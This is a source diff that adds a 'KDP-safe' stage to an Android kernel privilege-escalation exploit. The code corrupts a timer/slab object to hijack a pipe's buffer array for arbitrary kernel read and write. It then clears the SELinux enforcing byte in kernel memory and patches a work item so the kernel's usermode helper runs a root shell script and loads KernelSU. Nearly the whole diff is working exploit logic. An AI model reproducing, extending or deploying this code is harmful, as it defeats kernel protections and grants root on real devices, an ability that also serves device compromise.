@@ -60,6 +60,8 @@
 #include "arm_mode.h"
 #include "slide_scan.h"
 #include "support/trace_slide.h"
+#include "support/pipe_rw.h"
+#include "support/umh_core.h"
 #include "stat_line.h"
 #include "handoff_script.h"
 #include "kbuilds.h"
@@ -527,6 +529,22 @@ static unsigned long long g_slide;
 /* Low 21 bits of the boot slide; 0 until the calibration bootstrap finds a
  * physically misaligned load (docs/analysis/timer-runtime-slide-plan.md). */
 static unsigned long long g_slide_low21;
+
+/* --- KDP-safe pipe + UMH mode (docs/analysis/pipe-rw-carrier-plan.md) ----- */
+static const char *g_kdp_log_path;
+struct kdp_state
+{
+    struct pipe_rw prw;
+    struct pipe_rw_facts facts;
+    int active;
+    unsigned long long verify_page;
+    unsigned verify_off;
+    unsigned verify_len;
+    int mode;
+};
+static struct kdp_state g_kdp;
+static int g_kdp_stage;
+static int g_slide_known;
 
 /* A static call-site low21 as it appears in this boot's trace records: the
  * arm64 slide (KASLR offset | physical load misalignment) shifts the low 21
@@ -1851,7 +1869,17 @@ static void log_calibration_records(const unsigned char *b, size_t n, int pid,
 
 static unsigned long long calibrate_base(unsigned char *raw)
 {
-    unsigned long long hist[64] = {0}, hcnt[64] = {0};
+    /* One bucket per candidate (slab page, recent-pfn) base. A boot with a
+     * large or noisy recent-pfn set can produce thousands of bases; a
+     * 64-entry table filled before the true base appeared and dropped it (one
+     * OnePlus boot accepted a 31-vote wrong base and the pipe verify read the
+     * wrong page). */
+    enum { CALIB_HIST = 32768 };
+    static unsigned long long hist[CALIB_HIST];
+    static unsigned int hcnt[CALIB_HIST];
+
+    memset(hist, 0, sizeof hist);
+    memset(hcnt, 0, sizeof hcnt);
     unsigned long long recent[64];
     unsigned long long ptrs[512];
     int hc = 0, rn = 0, made = 0, me = getpid();
@@ -1884,7 +1912,22 @@ static unsigned long long calibrate_base(unsigned char *raw)
     }
 
     {
-        c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
+        unsigned long long site0 = 0;
+
+        c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, &site0);
+        if (c > 0 && site0 && STATIC_TIMER_SITE && !g_slide)
+        {
+            unsigned long long sl = site0 - STATIC_TIMER_SITE;
+
+            if (sl < (1ULL << 40))
+            {
+                g_slide = sl;
+                g_slide_low21 = sl & TIMER_MATCH_MASK;
+                g_slide_known = 1;
+                logf("[base] early slide=%#llx low21=%#llx site=%#llx\n", sl,
+                     g_slide_low21, site0);
+            }
+        }
         /*
          * The strict low21 filter above assumes a 2 MiB-aligned boot slide.
          * On a physically misaligned Image load (arm64 folds the load
@@ -1908,6 +1951,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
             {
                 g_slide = slide;
                 g_slide_low21 = slide & TIMER_MATCH_MASK;
+                g_slide_known = 1;
                 logf("[base] slide boot=%#llx low21=%#llx site=%#llx "
                      "count=%d second=%d candidates=%d made=%d\n",
                      slide, g_slide_low21, STATIC_TIMER_SITE + slide, win,
@@ -1953,7 +1997,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
                         f = 1;
                         break;
                     }
-                if (!f && hc < 64)
+                if (!f && hc < CALIB_HIST)
                 {
                     hist[hc] = base;
                     hcnt[hc] = 1;
@@ -3656,8 +3700,13 @@ static void write_handoff_sidecar(const char *script)
     if (!out)
         return;
     /* The timer's log is stdout (the service captures it); the core keeps its
-     * own line stream there and appends nothing to a file. */
-    fprintf(out, "LOG=''\nSAFE_MODE=0\nVRKO_SELINUX_BLOCK='auto'\n"
+     * own line stream there and appends nothing to a file. The KDP mode's
+     * helper runs detached, so it names a file instead. */
+    if (g_kdp_log_path && g_kdp_log_path[0] && !strchr(g_kdp_log_path, '\''))
+        fprintf(out, "LOG='%s'\n", g_kdp_log_path);
+    else
+        fprintf(out, "LOG=''\n");
+    fprintf(out, "SAFE_MODE=0\nVRKO_SELINUX_BLOCK='auto'\n"
                  "MODULE_PATH=''\nMODULE_KO=''\nTARGETS='");
     /* App-generated wire entries: no single quote can appear (paths and
      * package names only), so the value needs no escaping here. */
@@ -3750,6 +3799,23 @@ static void write_ksu_script(void)
             close(fd);
         }
     }
+}
+
+/* KDP-safe mode: the helper runs the shared handoff core as uid 0 in kernel
+ * context. Nothing here clobbers selinux_state's other fields, so the W1
+ * repair block is unnecessary; the core's restore_enforce puts enforcing back. */
+static int write_kdp_script(void)
+{
+    FILE *out = fopen(HANDOFF_SCRIPT_PATH, "w");
+
+    if (!out)
+        return -1;
+    fputs(kHandoffScript, out);
+    fputs("\nhandoff_run\n", out);
+    fclose(out);
+    (void)chmod(HANDOFF_SCRIPT_PATH, 0755);
+    write_handoff_sidecar(HANDOFF_SCRIPT_PATH);
+    return 0;
 }
 
 static int read_panic_on_warn(void)
@@ -5141,6 +5207,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     pfn = (V - g_base) >> 12;
     slab_pfn = pfn & ~1ULL;
     g_slide = site0 - STATIC_TIMER_SITE;
+    g_slide_known = 1;
     /* Consistency assertion: the site passed the adjusted low21 filter, so the
      * full slide's low 21 bits must equal the calibrated one. */
     if ((g_slide & TIMER_MATCH_MASK) != g_slide_low21)
@@ -5342,9 +5409,73 @@ static void run_plant(unsigned long long target, int tag, int mode,
             logf("[+] plant%d selinux ptr value=%#llx page=%#llx px=%#zx\n",
                  tag, P, page, px);
         }
+        else if (mode == 4)
+        {
+            /* Pipe verify plant: the erase writes the node address into
+             * pipe_inode_info.bufs and the payload page carries a crafted
+             * pipe_buffer at bufs[1] (node + 0x28) that reads a marker page. */
+            unsigned long long node = V + g_timer_node_off;
+            size_t arr = off + PIPE_RW_MAGIC_OFF;
+
+            if (!g_kdp.active || arr + g_kdp.facts.buffer_size > 0x2000 ||
+                arr + g_kdp.facts.buffer_size > SOCKBUF || !g_kdp.verify_page)
+            {
+                logf("[-] plant%d pipe verify: no room (off=%#zx)\n", tag, off);
+                plant_kill_group(T);
+                waitpid(T, NULL, 0);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
+                return;
+            }
+            build_payload(payload, off, node, target);
+            pipe_rw_put_entry(&g_kdp.facts, payload + arr, g_kdp.prw.ops_va,
+                              g_kdp.verify_page, g_kdp.verify_off,
+                              g_kdp.verify_len, 0);
+            logf("[+] plant%d pipe verify node=%#llx page=%#llx off=%#x "
+                 "len=%#x arr=%#zx\n", tag, node, g_kdp.verify_page,
+                 g_kdp.verify_off, g_kdp.verify_len, arr);
+        }
+        else if (mode == 5)
+        {
+            /* Pipe install plant: erase writes marker_va into target
+             * (pipe_inode_info.bufs). The marker page is shaped as the fake
+             * next node (P -> rb_right = node) below, before the spray. */
+            if (!g_kdp.active || !g_kdp.prw.marker_va)
+            {
+                logf("[-] plant%d pipe install: no marker page\n", tag);
+                plant_kill_group(T);
+                waitpid(T, NULL, 0);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
+                return;
+            }
+            build_payload(payload, off, g_kdp.prw.marker_va, target);
+            logf("[+] plant%d pipe install value=%#llx target=%#llx "
+                 "node=%#llx\n", tag, g_kdp.prw.marker_va, target,
+                 V + g_timer_node_off);
+        }
         else
         {
             build_payload(payload, off, 0, target);
+        }
+        if (mode == 5)
+        {
+            unsigned long long node = V + g_timer_node_off;
+            unsigned char *m = g_kdp.prw.marker;
+
+            if (m)
+            {
+                unsigned long long zero = 0;
+
+                memcpy(m + 0x00, &zero, 8);
+                memcpy(m + 0x08, &node, 8);
+                memcpy(m + 0x10, &zero, 8);
+                __sync_synchronize();
+            }
         }
         slab_usage("pre-exec");
         logf("[+] plant%d V=%#llx A=%#llx pfn=%#llx slab=%#llx slide=%#llx "
@@ -5849,6 +5980,392 @@ static void run_plant(unsigned long long target, int tag, int mode,
  * and reports readiness on fd 4.  On success it returns the cred address and
  * hands the pipe fds to the caller.
  */
+/* --- KDP-safe mode: pipe R/W carrier + UMH endgame -------------------------
+ * docs/analysis/pipe-rw-carrier-plan.md. One plant writes marker_va into our
+ * own pipe's pipe_inode_info.bufs (after a verify plant proves the marker
+ * PFN through the pipe); the pipe then gives arbitrary kernel R/W used to
+ * patch a static work item and run the root script through the kernel's own
+ * usermode helper. No credential write, so KDP does not apply. */
+#ifndef SYS_add_key
+#define SYS_add_key 217
+#endif
+#ifndef SYS_keyctl
+#define SYS_keyctl 219
+#endif
+
+static int kdp_io_read(void *ctx, uint64_t addr, uint64_t *out)
+{
+    return pipe_rw_read64((struct pipe_rw *)ctx, addr, out) == 0 ? 0 : -1;
+}
+
+static int kdp_io_write(void *ctx, uint64_t addr, uint64_t value)
+{
+    return pipe_rw_write64((struct pipe_rw *)ctx, addr, value) == 0 ? 0 : -1;
+}
+
+static int kdp_read_file(const char *path, char *buf, size_t cap)
+{
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    ssize_t n;
+
+    if (fd < 0 || cap == 0) return 0;
+    n = read(fd, buf, cap - 1);
+    close(fd);
+    if (n <= 0) return 0;
+    buf[n] = 0;
+    return (int)n;
+}
+
+static int kdp_module_loaded(void)
+{
+    char buf[4096];
+    int n = kdp_read_file("/proc/modules", buf, sizeof buf);
+
+    return n > 0 &&
+           (strncmp(buf, "kernelsu ", 9) == 0 ||
+            strstr(buf, "\nkernelsu ") != NULL);
+}
+
+static int kdp_enforce_is_one(void)
+{
+    char b[8];
+    int n = kdp_read_file("/sys/fs/selinux/enforce", b, sizeof b);
+
+    return n > 0 && b[0] == '1';
+}
+
+static int kdp_trigger(int host_kind)
+{
+    if (host_kind == 1)
+    {
+        int fd = open("/dev/binderfs/binder", O_RDWR | O_CLOEXEC);
+
+        if (fd < 0) fd = open("/dev/binder", O_RDWR | O_CLOEXEC);
+        if (fd < 0)
+        {
+            logf("[!] kdp: no binder device errno=%d\n", errno);
+            return 0;
+        }
+        logf("[+] kdp: binder trigger\n");
+        close(fd);
+        return 1;
+    }
+    if (host_kind == 2)
+    {
+        long key = syscall(SYS_add_key, "user", "ghostlock", "x", 1,
+                           -2 /* KEY_SPEC_PROCESS_KEYRING */);
+
+        if (key < 0)
+        {
+            logf("[!] kdp: add_key failed errno=%d\n", errno);
+            return 0;
+        }
+        logf("[+] kdp: key_gc trigger key=%ld\n", key);
+        (void)syscall(SYS_keyctl, 3 /* KEYCTL_REVOKE */, key, 0, 0, 0);
+        return 1;
+    }
+    return 0;
+}
+
+static int kdp_plant_once(unsigned long long target, int mode,
+                          struct plant_res *res, unsigned char *raw)
+{
+    for (int a = 0; a < 3; a++)
+    {
+        memset(res, 0, sizeof(*res));
+        run_plant(target, 1, mode, res, raw);
+        if (res->ok) return 0;
+        if (!res->retry) return -1;
+        if (res->timing_miss && res->timing.hold_unreturned) return -1;
+    }
+    return -1;
+}
+
+static int kdp_main(struct timer_profile *profile, unsigned char *raw)
+{
+    struct pipe_rw_facts f;
+    struct pipe_rw *prw = &g_kdp.prw;
+    struct plant_res r;
+    struct umh_core_facts core;
+    struct umh_core_io io;
+    char err[256] = {0};
+    char logbuf[16384];
+    unsigned long long image_runtime, static_load, phys_slide;
+    unsigned long long scratch_va, selinux_va;
+    uint64_t path_va, script_va, envp_va;
+    int verified = 0, installed = 0, triggered = 0, summary = 0;
+    int log_n = 0;
+    const char *log_path = "/data/local/tmp/.timer_kdp.log";
+    static const char s_path[] = "/system/bin/sh";
+    static const char s_script[] = "/data/local/tmp/ksu_stage.sh";
+    static const char s_env0[] = "PATH=/system/bin:/system/xbin:/vendor/bin";
+    static const char s_env1[] = "HOME=/";
+    static const char s_env2[] = "TMPDIR=/data/local/tmp";
+    static const char s_env3[] = "ANDROID_DATA=/data";
+    static const char s_env4[] = "ANDROID_ROOT=/system";
+
+    if (!profile->has_pipe || !profile->umh.present ||
+        !profile->has_scratch || !profile->has_image_base ||
+        !profile->has_phys_load || !g_slide_known)
+    {
+        logf("[-] kdp: profile lacks the pipe/umh/scratch/image/phys facts\n");
+        return 1;
+    }
+    memset(&f, 0, sizeof f);
+    f = profile->pipe;
+    image_runtime = profile->image_base + g_slide;
+    static_load = profile->phys_load;
+    phys_slide = ((g_slide & TIMER_MATCH_MASK) -
+                  (static_load & TIMER_MATCH_MASK)) &
+                 TIMER_MATCH_MASK;
+    f.image_base = image_runtime;
+    f.image_phys_load = static_load + phys_slide;
+    if (!g_base) return 1;
+    f.phys_offset = f.page_offset_base - g_base;
+    f.image_window = 0x4000000ULL;
+    logf("[+] kdp: image_runtime=%#llx slide=%#llx phys_load=%#llx "
+         "phys_offset=%#llx ops=%#llx\n", image_runtime, g_slide,
+         f.image_phys_load, f.phys_offset,
+         pipe_rw_ops_va(&f));
+
+    /* The timer route starts under enforcing SELinux, where a Samsung policy
+     * can deny the shell read of the tracefs event `id` files; the page
+     * event id discovered by pairing is the same type the trace records
+     * carry. */
+    if (pipe_rw_prepare_hinted(prw, &f, g_t_page_alloc, 0, err,
+                               sizeof err) != 0)
+    {
+        logf("[-] kdp: pipe prepare failed: %s\n", err);
+        return 1;
+    }
+    g_kdp.facts = f;
+    g_kdp.active = 1;
+    logf("[+] kdp: pipe_info=%#llx ring=%#llx marker=%#llx cands=%d "
+         "ops=%#llx\n", prw->pipe_info, prw->orig_bufs, prw->marker_va,
+         prw->cand_count, prw->ops_va);
+
+    /* Verify each marker candidate with a verify plant (bufs = node address;
+     * the payload page's fake pipe_buffer reads the candidate page). */
+    for (int c = 0; c < prw->cand_count && !verified; c++)
+    {
+        unsigned long long cand_va = pipe_rw_pfn_va(&f, prw->cand_pfn[c]);
+        unsigned long long page =
+            cand_va ? pipe_rw_page_of_va(&f, cand_va) : 0;
+        uint64_t magic = PIPE_RW_MAGIC;
+
+        if (!cand_va || !page) continue;
+        g_kdp.verify_page = page;
+        g_kdp.verify_off = PIPE_RW_MAGIC_OFF;
+        g_kdp.verify_len = 0x1000u - PIPE_RW_MAGIC_OFF;
+        memcpy(prw->marker + PIPE_RW_MAGIC_OFF, &magic, 8);
+        __sync_synchronize();
+        logf("[+] kdp: verify candidate %d pfn=%#llx va=%#llx page=%#llx\n",
+             c, prw->cand_pfn[c], cand_va, page);
+        if (kdp_plant_once(prw->pipe_info + f.bufs, 4, &r, raw) != 0)
+        {
+            logf("[!] kdp: verify plant failed candidate %d\n", c);
+            continue;
+        }
+        {
+            unsigned long long val = 0;
+            ssize_t rn = read(prw->pipefd[0], &val, sizeof val);
+
+            logf("[i] kdp: verify read n=%zd val=%#llx want=%#llx\n", rn, val,
+                 (unsigned long long)PIPE_RW_MAGIC);
+            if (rn == (ssize_t)sizeof(val) && val == PIPE_RW_MAGIC)
+            {
+                if (pipe_rw_select_candidate(prw, c) == 0)
+                    verified = 1;
+            }
+        }
+    }
+    if (!verified)
+    {
+        logf("[-] kdp: no marker candidate verified (%d)\n", prw->cand_count);
+        park_forever("kdp marker verify failed");
+    }
+    logf("[+] kdp: marker verified va=%#llx\n", prw->marker_va);
+
+    for (int a = 0; a < 3 && !installed; a++)
+    {
+        logf("[+] kdp: install plant %d/3 target=%#llx value=%#llx\n", a + 1,
+             pipe_rw_install_target(prw), prw->marker_va);
+        if (kdp_plant_once(pipe_rw_install_target(prw), 5, &r, raw) == 0 &&
+            pipe_rw_probe(prw))
+            installed = 1;
+        else
+            logf("[!] kdp: install attempt %d missed\n", a + 1);
+    }
+    if (!installed)
+    {
+        logf("[-] kdp: pipe install failed\n");
+        park_forever("kdp pipe install failed");
+    }
+    pipe_rw_marker_reset(prw);
+    logf("[+] kdp: pipe carrier armed; pipe R/W active\n");
+
+    /* Scratch strings, argv/envp arrays and completion (direct-map alias of
+     * the image's anchor scratch page). */
+    scratch_va = pipe_rw_direct_of_va(&f, image_runtime + profile->scratch_image);
+    if (!scratch_va)
+    {
+        logf("[-] kdp: scratch alias unresolved\n");
+        if (pipe_rw_restore(prw) != 0) park_forever("kdp restore failed");
+        return 1;
+    }
+    path_va = scratch_va + 0x400;
+    script_va = scratch_va + 0x420;
+    envp_va = scratch_va + 0x600;
+    {
+        int ok = pipe_rw_write(prw, path_va, s_path, sizeof s_path) == 0 &&
+                 pipe_rw_write(prw, script_va, s_script, sizeof s_script) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x440, s_env0,
+                               sizeof s_env0) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x480, s_env1,
+                               sizeof s_env1) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x4a0, s_env2,
+                               sizeof s_env2) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x4c0, s_env3,
+                               sizeof s_env3) == 0 &&
+                 pipe_rw_write(prw, scratch_va + 0x4e0, s_env4,
+                               sizeof s_env4) == 0;
+        uint64_t envp[6];
+
+        envp[0] = scratch_va + 0x440;
+        envp[1] = scratch_va + 0x480;
+        envp[2] = scratch_va + 0x4a0;
+        envp[3] = scratch_va + 0x4c0;
+        envp[4] = scratch_va + 0x4e0;
+        envp[5] = 0;
+        for (int i = 0; i < 6 && ok; i++)
+            if (pipe_rw_write64(prw, envp_va + (unsigned)i * 8,
+                                envp[i]) != 0)
+                ok = 0;
+        if (!ok)
+        {
+            logf("[-] kdp: scratch write failed\n");
+            if (pipe_rw_restore(prw) != 0)
+                park_forever("kdp restore failed");
+            return 1;
+        }
+    }
+
+    /* SELinux: one R/W byte clears enforcing (initialized/policy untouched);
+     * the handoff core's restore_enforce puts enforcing back. */
+    selinux_va = profile->kb.selinux_state + g_slide +
+                 g_selinux_enforcing_off;
+    {
+        unsigned char zero = 0, back = 0xff;
+
+        if (pipe_rw_write(prw, selinux_va, &zero, 1) != 0 ||
+            pipe_rw_read(prw, selinux_va, &back, 1) != 0 || back != 0)
+            logf("[!] kdp: selinux enforce byte write failed (back=%#x)\n",
+                 back);
+        else
+            logf("[+] kdp: selinux enforcing byte cleared\n");
+    }
+
+    g_kdp_log_path = log_path;
+    unlink(log_path);
+    if (write_kdp_script() != 0)
+    {
+        logf("[-] kdp: cannot write handoff script\n");
+        if (pipe_rw_restore(prw) != 0) park_forever("kdp restore failed");
+        return 1;
+    }
+
+    memset(&core, 0, sizeof core);
+    core.exec_work = profile->umh.exec_work;
+    core.work_func = profile->umh.work_func;
+    core.sub_complete = profile->umh.sub_complete;
+    core.sub_path = profile->umh.sub_path;
+    core.sub_argv = profile->umh.sub_argv;
+    core.sub_envp = profile->umh.sub_envp;
+    core.sub_wait = profile->umh.sub_wait;
+    core.sub_init = profile->umh.sub_init;
+    core.sub_cleanup = profile->umh.sub_cleanup;
+    core.comp_task_list = profile->umh.comp_task_list;
+    core.host.symbol = profile->umh.host_symbol;
+    core.host.restorable = 1;
+    for (int i = 0; i < 8; i++)
+    {
+        core.host.has[i] = profile->umh.host_has[i];
+        core.host.original[i] = profile->umh.host_original[i];
+    }
+    io.ctx = prw;
+    io.read64 = kdp_io_read;
+    io.write64 = kdp_io_write;
+    if (umh_core_queue(&io, &core, image_runtime, path_va, path_va, script_va,
+                       0, scratch_va + 0x200, scratch_va + 0x300,
+                       envp_va) != 0)
+    {
+        logf("[-] kdp: host patch failed; restoring\n");
+        umh_core_restore(&io, &core, image_runtime);
+        if (pipe_rw_restore(prw) != 0) park_forever("kdp restore failed");
+        return 1;
+    }
+    logf("[+] kdp: host=%s patched (work.func=%#llx)\n",
+         profile->umh.host_kind == 1 ? "binder" : "key_gc",
+         image_runtime + core.exec_work);
+
+    triggered = kdp_trigger(profile->umh.host_kind);
+    if (triggered)
+    {
+        for (int i = 0; i < 600; i++)
+        {
+            {
+                /* Keep the last successful read: once the handoff core
+                 * restores enforcing, a later read of the helper's log file
+                 * can be denied and must not discard the summary line. */
+                char tmp[16384];
+                int tn = kdp_read_file(log_path, tmp, sizeof tmp);
+
+                if (tn > 0)
+                {
+                    memcpy(logbuf, tmp, (size_t)tn);
+                    log_n = tn;
+                }
+            }
+            if (log_n > 0 && strstr(logbuf, "HANDOFF-SUMMARY"))
+            {
+                summary = 1;
+                if (kdp_enforce_is_one()) break;
+            }
+            if (i == 100 && !summary)
+                logf("[i] kdp: waiting for the helper handoff\n");
+            usleep(100000);
+        }
+    }
+    umh_core_restore(&io, &core, image_runtime);
+    if (pipe_rw_restore(prw) != 0)
+    {
+        logf("[-] kdp: bufs restore failed; parking\n");
+        for (;;) pause();
+    }
+    logf("[+] kdp: host restored, pipe bufs restored\n");
+    logf("[+] kdp: enforce=%d after handoff\n", kdp_enforce_is_one());
+    if (log_n > 0)
+        logf("[i] kdp: helper log:\n%s\n", logbuf);
+    {
+        int ok = (log_n > 0 &&
+                  strstr(logbuf, "HANDOFF-SUMMARY handoff=ok") != NULL) ||
+                 kdp_module_loaded();
+
+        if (ok)
+        {
+            logf("[+] KSU_LOADED\n");
+            logf("[+] done; KDP pipe carrier page held until reboot (expected)\n");
+            report_verdict(0);
+            for (;;) pause();
+        }
+        logf("[-] kdp: handoff did not complete (summary=%d enforce=%d "
+             "module=%d)\n", summary, kdp_enforce_is_one(),
+             kdp_module_loaded());
+        report_verdict(2);
+        for (;;) pause();
+    }
+}
+
 static unsigned long long leak_cred(unsigned char *raw,
                                     pid_t *out_pid, int *out_go, int *out_st,
                                     int shell_mode,
@@ -6700,6 +7217,8 @@ int main(int argc, char **argv)
         ids_only = 1;
     if (!strcmp(mode, "fake"))
         g_fake_stage = 1;
+    if (!strcmp(mode, "kdp"))
+        g_kdp_stage = 1;
 
     if (have_profile)
     {
@@ -6755,6 +7274,14 @@ int main(int argc, char **argv)
     }
     prefill_timers(PREFILL_TIMERS);
 
+    /* The plant's spray socket pool and its per-CPU trace fds must exist
+     * before the first plant. The KDP-safe mode plants directly, skipping
+     * the credential leak entirely. */
+    ensure_pool();
+    ensure_raw();
+    if (g_kdp_stage)
+        return kdp_main(&profile, raw);
+
     pid_t C = -1;
     int go_fd = -1, st_fd = -1;
     unsigned long long R = leak_cred(raw, &C, &go_fd, &st_fd, shell_mode,
@@ -6776,8 +7303,6 @@ int main(int argc, char **argv)
     }
     if (g_fake_stage)
         write_ksu_script();
-    ensure_pool();
-    ensure_raw();
 
     unsigned long long fake_cred_a = 0; /* the verified-repair target */
 
